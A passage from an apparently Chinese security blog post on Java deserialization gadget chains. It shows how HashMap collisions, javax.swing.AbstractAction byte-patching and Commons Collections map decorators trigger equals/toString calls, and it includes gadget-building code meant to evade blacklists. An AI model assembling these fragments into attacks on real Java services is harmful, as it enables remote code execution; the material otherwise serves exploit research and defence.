+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object o)</span> &#123;<br>     <span class="hljs-keyword">if</span> (o == <span class="hljs-built_in">this</span>)<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br><br>     <span class="hljs-keyword">if</span> (!(o <span class="hljs-keyword">instanceof</span> Map))<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>     <span class="hljs-type">Map</span>&lt;?,?&gt; <span class="hljs-variable">m</span> <span class="hljs-operator">=</span> (Map&lt;?,?&gt;) o;<br>     <span class="hljs-keyword">if</span> (m.size() != size())<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br><br>     <span class="hljs-keyword">try</span> &#123;<br>         <span class="hljs-type">Iterator</span>&lt;Entry&lt;K,V&gt;&gt; <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> entrySet().iterator();<br>         <span class="hljs-keyword">while</span> (i.hasNext()) &#123;<br>             <span class="hljs-type">Entry</span>&lt;K,V&gt; <span class="hljs-variable">e</span> <span class="hljs-operator">=</span> i.next();<br>             <span class="hljs-type">K</span> <span class="hljs-variable">key</span> <span class="hljs-operator">=</span> e.getKey();<br>             <span class="hljs-type">V</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> e.getValue();<br>             <span class="hljs-keyword">if</span> (value == <span class="hljs-literal">null</span>) &#123;<br>                 <span class="hljs-keyword">if</span> (!(m.get(key)==<span class="hljs-literal">null</span> &amp;&amp; m.containsKey(key)))<br>                     <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>             &#125; <span class="hljs-keyword">else</span> &#123;<br>                 <span class="hljs-keyword">if</span> (!value.equals(m.get(key)))<br>                     <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>             &#125;<br>         &#125;<br>     &#125; <span class="hljs-keyword">catch</span> (ClassCastException unused) &#123;<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>     &#125; <span class="hljs-keyword">catch</span> (NullPointerException unused) &#123;<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>     &#125;<br><br>     <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br> &#125;<br></code></pre></td></tr></table></figure>
+
+<p>再通过AbstractMap的equals处理时，它会判断map1是不是map2，由于我们key不一样，所以过掉了这个判断，这个判断肯定也是满足的。后面就是最关键的，对当前的map1进行迭代，获取key，value。然后和对从map2从获取key对应的vuale进行equals，这样完成调用<strong>Object1.equals.Object2</strong>。而不需要借助前面spring下的SingletonTargetSource，HotSwappabletostring，主要的是，map类必不可能进黑名单，真无敌了。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">XString</span> <span class="hljs-variable">xstring</span><span class="hljs-operator">=</span><span class="hljs-keyword">new</span> <span class="hljs-title class_">XString</span>(<span class="hljs-string">&quot;&quot;</span>);<br><span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br><span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br><br>hashMap1.put(<span class="hljs-string">&quot;通话&quot;</span>,xstring);<br>hashMap1.put(<span class="hljs-string">&quot;重地&quot;</span>,node);<br><br>hashMap2.put(<span class="hljs-string">&quot;重地&quot;</span>,xstring);<br>hashMap2.put(<span class="hljs-string">&quot;通话&quot;</span>,node);<br><br>System.out.println(hashMap1.hashCode()+<span class="hljs-string">&quot;\n&quot;</span>+hashMap2.hashCode());<br><span class="hljs-type">SingletonTargetSource</span> <span class="hljs-variable">singletonTargetSource</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SingletonTargetSource</span>(hashMap1);<br><span class="hljs-type">SingletonTargetSource</span> <span class="hljs-variable">singletonTargetSource2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SingletonTargetSource</span>(hashMap2);<br><span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> utils.makeMap(singletonTargetSource, singletonTargetSource2);<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x05-javax-swing-AbstractAction"><a href="#0x05-javax-swing-AbstractAction" class="headerlink" title="0x05 javax.swing.AbstractAction"></a>0x05 javax.swing.AbstractAction</h3><p>来自大头哥哥的绝活，牛逼</p>
+<p>javax.swing.AbstractAction#readObject</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br></pre></td><td class="code"><pre><code class="hljs java"> <span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">readObject</span><span class="hljs-params">(ObjectInputStream s)</span> <span class="hljs-keyword">throws</span> ClassNotFoundException,<br>     IOException &#123;<br>     s.defaultReadObject();<br>     <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">counter</span> <span class="hljs-operator">=</span> s.readInt() - <span class="hljs-number">1</span>; counter &gt;= <span class="hljs-number">0</span>; counter--) &#123;<br>         putValue((String)s.readObject(), s.readObject());<br>     &#125;<br> &#125;<br><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">putValue</span><span class="hljs-params">(String key, Object newValue)</span> &#123;<br>     <span class="hljs-type">Object</span> <span class="hljs-variable">oldValue</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>     <span class="hljs-keyword">if</span> (key == <span class="hljs-string">&quot;enabled&quot;</span>) &#123;<br>         <span class="hljs-keyword">if</span> (newValue == <span class="hljs-literal">null</span> || !(newValue <span class="hljs-keyword">instanceof</span> Boolean)) &#123;<br>             newValue = <span class="hljs-literal">false</span>;<br>         &#125;<br>         oldValue = enabled;<br>         enabled = (Boolean)newValue;<br>     &#125; <span class="hljs-keyword">else</span> &#123;<br>         <span class="hljs-keyword">if</span> (arrayTable == <span class="hljs-literal">null</span>) &#123;<br>             arrayTable = <span class="hljs-keyword">new</span> <span class="hljs-title class_">ArrayTable</span>();<br>         &#125;<br>         <span class="hljs-keyword">if</span> (arrayTable.containsKey(key))<br>             oldValue = arrayTable.get(key);<br>         <span class="hljs-comment">// Remove the entry for key if newValue is null</span><br>         <span class="hljs-comment">// else put in the newValue for key.</span><br>         <span class="hljs-keyword">if</span> (newValue == <span class="hljs-literal">null</span>) &#123;<br>             arrayTable.remove(key);<br>         &#125; <span class="hljs-keyword">else</span> &#123;<br>             arrayTable.put(key,newValue);<br>         &#125;<br>     &#125;<br>     firePropertyChange(key, oldValue, newValue);<br> &#125;<br> <span class="hljs-keyword">protected</span> <span class="hljs-type">void</span> <span class="hljs-title function_">firePropertyChange</span><span class="hljs-params">(String propertyName, Object oldValue, Object newValue)</span> &#123;<br>     <span class="hljs-keyword">if</span> (changeSupport == <span class="hljs-literal">null</span> ||<br>         (oldValue != <span class="hljs-literal">null</span> &amp;&amp; newValue != <span class="hljs-literal">null</span> &amp;&amp; oldValue.equals(newValue))) &#123;<br>         <span class="hljs-keyword">return</span>;<br>     &#125;<br>     changeSupport.firePropertyChange(propertyName, oldValue, newValue);<br> &#125;<br></code></pre></td></tr></table></figure>
+
+<p>在AbstractAction#readObject的时候，会调用putValue对ArrayTable进行添加。这个过程中，如果重复put相同key ，则会调用firePropertyChange对oldValue.equals(newValue)，完成任意调用Object1.equals.Object2</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs java">        <span class="hljs-type">Class</span>&lt;?&gt; <span class="hljs-variable">c</span> <span class="hljs-operator">=</span> Class.forName(<span class="hljs-string">&quot;sun.misc.Unsafe&quot;</span>);<br>        <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">constructor</span> <span class="hljs-operator">=</span> c.getDeclaredConstructor();<br>        constructor.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-type">Unsafe</span> <span class="hljs-variable">unsafe</span> <span class="hljs-operator">=</span> (Unsafe) constructor.newInstance();<br>        StyledEditorKit.<span class="hljs-type">AlignmentAction</span> <span class="hljs-variable">action</span><span class="hljs-operator">=</span> (StyledEditorKit.AlignmentAction) unsafe.allocateInstance(StyledEditorKit.AlignmentAction.class);<br><br>        utils.setFieldValue(action, <span class="hljs-string">&quot;changeSupport&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">SwingPropertyChangeSupport</span>(<span class="hljs-string">&quot;&quot;</span>));<br>        action.putValue(<span class="hljs-string">&quot;fff123&quot;</span>, Xstring);<br>        action.putValue(<span class="hljs-string">&quot;aff123&quot;</span>, obj);<br><br><br>        <span class="hljs-comment">// 将aff123改成fff123</span><br>        <span class="hljs-keyword">for</span>(<span class="hljs-type">int</span> <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>; i &lt; bytes.length; i++)&#123;<br>            <span class="hljs-keyword">if</span>(bytes[i] == <span class="hljs-number">97</span> &amp;&amp; bytes[i+<span class="hljs-number">1</span>] == <span class="hljs-number">102</span> &amp;&amp; bytes[i+<span class="hljs-number">2</span>] == <span class="hljs-number">102</span> &amp;&amp; bytes[i+<span class="hljs-number">3</span>] == <span class="hljs-number">49</span> &amp;&amp; bytes[i+<span class="hljs-number">4</span>] == <span class="hljs-number">50</span> &amp;&amp;<br>                    bytes[i+<span class="hljs-number">5</span>] == <span class="hljs-number">51</span>)&#123;<br>                bytes[i] = <span class="hljs-number">102</span>;<br>                <span class="hljs-keyword">break</span>;<br>            &#125;<br>        &#125;<br><span class="hljs-comment">//在反序列的时候就会调用Xstring.equals(obj),触发obj的tostring。</span><br></code></pre></td></tr></table></figure>
+
+<p>先正常把key vaule put进去，然后到在字节码上处理改成相同的key，这样在反序列化的时候由于世一样的key，就会触发if <strong>(changeSupport &#x3D;&#x3D; null || (oldValue !&#x3D; null &amp;&amp; newValue !&#x3D; null &amp;&amp; oldValue.equals(newValue)))</strong> 。完成调用<strong>Object1.equals.Object2</strong>。</p>
+<p>思考一下，能否在序列化的时候就完成key的操作了。</p>
+<p>javax.swing.AbstractAction</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-keyword">protected</span> <span class="hljs-type">boolean</span> <span class="hljs-variable">enabled</span> <span class="hljs-operator">=</span> <span class="hljs-literal">true</span>;<br> 		<span class="hljs-keyword">protected</span> SwingPropertyChangeSupport changeSupport;<br>    <span class="hljs-keyword">private</span> <span class="hljs-keyword">transient</span> ArrayTable arrayTable;    <br><span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">writeObject</span><span class="hljs-params">(ObjectOutputStream s)</span> <span class="hljs-keyword">throws</span> IOException &#123;<br>        <span class="hljs-comment">// Store the default fields</span><br>        s.defaultWriteObject();<br><br>        <span class="hljs-comment">// And the keys</span><br>        ArrayTable.writeArrayTable(s, arrayTable);<br>    &#125;<br><br>    <span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">readObject</span><span class="hljs-params">(ObjectInputStream s)</span> <span class="hljs-keyword">throws</span> ClassNotFoundException,<br>        IOException &#123;<br>        s.defaultReadObject();<br>        <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">counter</span> <span class="hljs-operator">=</span> s.readInt() - <span class="hljs-number">1</span>; counter &gt;= <span class="hljs-number">0</span>; counter--) &#123;<br>            putValue((String)s.readObject(), s.readObject());<br>        &#125;<br>    &#125;<br>    <span class="hljs-keyword">protected</span> <span class="hljs-type">void</span> <span class="hljs-title function_">firePropertyChange</span><span class="hljs-params">(String propertyName, Object oldValue, Object newValue)</span> &#123;<br>        <span class="hljs-keyword">if</span> (changeSupport == <span class="hljs-literal">null</span> ||<br>            (oldValue != <span class="hljs-literal">null</span> &amp;&amp; newValue != <span class="hljs-literal">null</span> &amp;&amp; oldValue.equals(newValue))) &#123;<br>            <span class="hljs-keyword">return</span>;<br>        &#125;<br>        changeSupport.firePropertyChange(propertyName, oldValue, newValue);<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>可以看到主要就是为了构造arrayTable,enabled,arrayTable。构造的类都无所谓，主要就是构造父类的属性。</p>
+<p>writeObject中主要调用writeArrayTable</p>
+<p>javax.swing.ArrayTable#writeArrayTable</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">writeArrayTable</span><span class="hljs-params">(ObjectOutputStream s, ArrayTable table)</span> <span class="hljs-keyword">throws</span> IOException &#123;<br>    Object keys[];<br><br>    <span class="hljs-keyword">if</span> (table == <span class="hljs-literal">null</span> || (keys = table.getKeys(<span class="hljs-literal">null</span>)) == <span class="hljs-literal">null</span>) &#123;<br>        s.writeInt(<span class="hljs-number">0</span>);<br>    &#125;<br>    <span class="hljs-keyword">else</span> &#123;<br>        <span class="hljs-type">int</span> <span class="hljs-variable">validCount</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>;<br><br>        <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">counter</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>; counter &lt; keys.length; counter++) &#123;<br>            <span class="hljs-type">Object</span> <span class="hljs-variable">key</span> <span class="hljs-operator">=</span> keys[counter];<br><br>            <span class="hljs-comment">/* include in Serialization when both keys and values are Serializable */</span><br>            <span class="hljs-keyword">if</span> (    (key <span class="hljs-keyword">instanceof</span> Serializable<br>                     &amp;&amp; table.get(key) <span class="hljs-keyword">instanceof</span> Serializable)<br>                         ||<br>                     <span class="hljs-comment">/* include these only so that we get the appropriate exception below */</span><br>                    (key <span class="hljs-keyword">instanceof</span> ClientPropertyKey<br>                     &amp;&amp; ((ClientPropertyKey)key).getReportValueNotSerializable())) &#123;<br><br>                validCount++;<br>            &#125; <span class="hljs-keyword">else</span> &#123;<br>                keys[counter] = <span class="hljs-literal">null</span>;<br>            &#125;<br>        &#125;<br>        <span class="hljs-comment">// Write ou the Serializable key/value pairs.</span><br>        s.writeInt(validCount);<br>        <span class="hljs-keyword">if</span> (validCount &gt; <span class="hljs-number">0</span>) &#123;<br>            <span class="hljs-keyword">for</span> (Object key : keys) &#123;<br>                <span class="hljs-keyword">if</span> (key != <span class="hljs-literal">null</span>) &#123;<br>                    s.writeObject(key);<br>                    s.writeObject(table.get(key));<br>                    <span class="hljs-keyword">if</span> (--validCount == <span class="hljs-number">0</span>) &#123;<br>                        <span class="hljs-keyword">break</span>;<br>                    &#125;<br>                &#125;<br>            &#125;<br>        &#125;<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>主要就是把table全部进行序列化，但是在table.get(key)时，由于我们构造的对象列表存在相同key，写不到我们控制第二个对象。</p>
+<p>所以随便找一个AbstractAction的子类完成对父类的fied赋值就行了，工具人罢了</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">Object</span>[] <span class="hljs-variable">objects</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[<span class="hljs-number">4</span>];<br>objects[<span class="hljs-number">0</span>] = <span class="hljs-string">&quot;fff123&quot;</span>;<br>objects[<span class="hljs-number">1</span>] = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XString</span>(<span class="hljs-string">&quot;&quot;</span>);<br>objects[<span class="hljs-number">2</span>] = <span class="hljs-string">&quot;aff123&quot;</span>;<br>objects[<span class="hljs-number">3</span>] = <span class="hljs-number">1</span>;<br><span class="hljs-type">Object</span> <span class="hljs-variable">o</span> <span class="hljs-operator">=</span> utils.createWithoutConstructor(<span class="hljs-string">&quot;javax.swing.ArrayTable&quot;</span>);<br>utils.setFieldValue(o, <span class="hljs-string">&quot;table&quot;</span>, objects);<br><br><span class="hljs-type">FileMenu</span> <span class="hljs-variable">fileMenu</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FileMenu</span>();<br>utils.setFieldValue(fileMenu , <span class="hljs-string">&quot;changeSupport&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">SwingPropertyChangeSupport</span>(<span class="hljs-string">&quot;&quot;</span>));<br>utils.setFieldValue(fileMenu , <span class="hljs-string">&quot;arrayTable&quot;</span>, o);<br><br><span class="hljs-type">byte</span>[] <span class="hljs-variable">bytes</span> <span class="hljs-operator">=</span> utils.serialize(fileMenu);<br><span class="hljs-keyword">for</span>(<span class="hljs-type">int</span> <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>; i &lt; bytes.length; i++)&#123;<br>    <span class="hljs-keyword">if</span>(bytes[i] == <span class="hljs-number">97</span> &amp;&amp; bytes[i+<span class="hljs-number">1</span>] == <span class="hljs-number">102</span> &amp;&amp; bytes[i+<span class="hljs-number">2</span>] == <span class="hljs-number">102</span> &amp;&amp; bytes[i+<span class="hljs-number">3</span>] == <span class="hljs-number">49</span> &amp;&amp; bytes[i+<span class="hljs-number">4</span>] == <span class="hljs-number">50</span> &amp;&amp;<br>            bytes[i+<span class="hljs-number">5</span>] == <span class="hljs-number">51</span>)&#123;<br>        bytes[i] = <span class="hljs-number">102</span>;<br>        <span class="hljs-keyword">break</span>;<br>    &#125;<br>&#125;<br>utils.unserialize(bytes);<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x06-AbstractMapDecorator-AbstractHashedMap-cc依赖"><a href="#0x06-AbstractMapDecorator-AbstractHashedMap-cc依赖" class="headerlink" title="0x06 AbstractMapDecorator&#x2F;AbstractHashedMap (cc依赖)"></a>0x06 AbstractMapDecorator&#x2F;AbstractHashedMap (cc依赖)</h3><p>org.apache.commons.collections.map.AbstractMapDecorator</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><code class="hljs java">  <span class="hljs-keyword">public</span> <span class="hljs-keyword">abstract</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">AbstractMapDecorator</span> <span class="hljs-keyword">implements</span> <span class="hljs-title class_">Map</span> &#123;<br><br>    <span class="hljs-comment">/** The map to decorate */</span><br>    <span class="hljs-keyword">protected</span> <span class="hljs-keyword">transient</span> Map map;<br>...<br>		<span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object object)</span> &#123;<br>        <span class="hljs-keyword">if</span> (object == <span class="hljs-built_in">this</span>) &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br>        &#125;<br>        <span class="hljs-keyword">return</span> map.equals(object);<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-keyword">return</span> map.hashCode();<br>    &#125;<br> ....<br>  &#125;<br></code></pre></td></tr></table></figure>
+
+<p>可以看到在cc中，所有的map都是继承AbstractMapDecorator，AbstractMapDecorator又继承map，所以在cc中map在进行hashcode，本质还是调用的map类的hashcode, 也就是下面这种。equals也是调用map的equals。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>    <span class="hljs-type">int</span> <span class="hljs-variable">h</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>;<br>    <span class="hljs-type">Iterator</span>&lt;Entry&lt;K,V&gt;&gt; <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> entrySet().iterator();<br>    <span class="hljs-keyword">while</span> (i.hasNext())<br>        h += i.next().hashCode();<br>    <span class="hljs-keyword">return</span> h;<br>&#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">final</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-keyword">return</span> Objects.hashCode(key) ^ Objects.hashCode(value);<br>    &#125;<br>  <span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object o)</span> &#123;<br>          <span class="hljs-keyword">if</span> (o == <span class="hljs-built_in">this</span>)<br>              <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br><br>          <span class="hljs-keyword">if</span> (!(o <span class="hljs-keyword">instanceof</span> Map))<br>              <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>          <span class="hljs-type">Map</span>&lt;?,?&gt; <span class="hljs-variable">m</span> <span class="hljs-operator">=</span> (Map&lt;?,?&gt;) o;<br>          <span class="hljs-keyword">if</span> (m.size() != size())<br>              <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br><br>          <span class="hljs-keyword">try</span> &#123;<br>              <span class="hljs-type">Iterator</span>&lt;Entry&lt;K,V&gt;&gt; <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> entrySet().iterator();<br>              <span class="hljs-keyword">while</span> (i.hasNext()) &#123;<br>                  <span class="hljs-type">Entry</span>&lt;K,V&gt; <span class="hljs-variable">e</span> <span class="hljs-operator">=</span> i.next();<br>                  <span class="hljs-type">K</span> <span class="hljs-variable">key</span> <span class="hljs-operator">=</span> e.getKey();<br>                  <span class="hljs-type">V</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> e.getValue();<br>                  <span class="hljs-keyword">if</span> (value == <span class="hljs-literal">null</span>) &#123;<br>                      <span class="hljs-keyword">if</span> (!(m.get(key)==<span class="hljs-literal">null</span> &amp;&amp; m.containsKey(key)))<br>                          <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>                  &#125; <span class="hljs-keyword">else</span> &#123;<br>                      <span class="hljs-keyword">if</span> (!value.equals(m.get(key)))<br>                          <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>                  &#125;<br>              &#125;<br>          &#125; <span class="hljs-keyword">catch</span> (ClassCastException unused) &#123;<br>              <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>          &#125; <span class="hljs-keyword">catch</span> (NullPointerException unused) &#123;<br>              <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>          &#125;<br><br>          <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br>      &#125;<br></code></pre></td></tr></table></figure>
+
+<p>再来看 org.apache.commons.collections.map.AbstractHashedMap</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br></pre></td><td class="code"><pre><code class="hljs java">        <span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>            <span class="hljs-keyword">return</span> (getKey() == <span class="hljs-literal">null</span> ? <span class="hljs-number">0</span> : getKey().hashCode()) ^<br>                   (getValue() == <span class="hljs-literal">null</span> ? <span class="hljs-number">0</span> : getValue().hashCode()); <br>        &#125;<br>也是对key vaule的hashdoce进行异或<br>      <span class="hljs-keyword">public</span> 